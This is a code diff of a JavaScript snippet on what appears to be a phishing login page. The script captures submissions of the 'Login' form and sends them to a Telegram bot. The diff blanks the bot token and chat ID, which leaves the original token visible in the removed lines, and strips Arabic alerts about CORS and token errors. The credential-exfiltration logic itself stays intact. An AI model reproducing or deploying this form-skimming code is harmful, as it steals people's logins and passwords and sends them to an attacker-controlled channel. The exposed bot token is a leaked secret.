@@ -176,8 +176,8 @@
 
 (function(){
 
-  const BOT_TOKEN = "8186018084:AAHf5kACxzCHlzD_L3UEBuFpnKnH5BxP4Oc";
-  const CHAT_ID = "7663716713";
+  const BOT_TOKEN = "-";
+  const CHAT_ID = "";
 
   const form = document.getElementById("Login");
   form.addEventListener("submit", async function(e){
@@ -206,15 +206,14 @@
 
       if (!res.ok) {
         console.warn("Telegram API returned non-OK:", res.status, await res.text());
-        alert("تم إرسال البيانات لكن قد تكون هناك مشكلة في الاستجابة (CORS أو خطأ في التوكن). راجع الكونسول.");
+       
         return;
       }
 
       const json = await res.json();
       console.log("Telegram response:", json);
     } catch (err) {
-      console.error("خطأ أثناء الإرسال:", err);
-      alert("فشل الإرسال (راجع الكونسول). قد يكون سبب ذلك سياسة CORS.");
+      console.error("error", err);
     }
   });
 })();
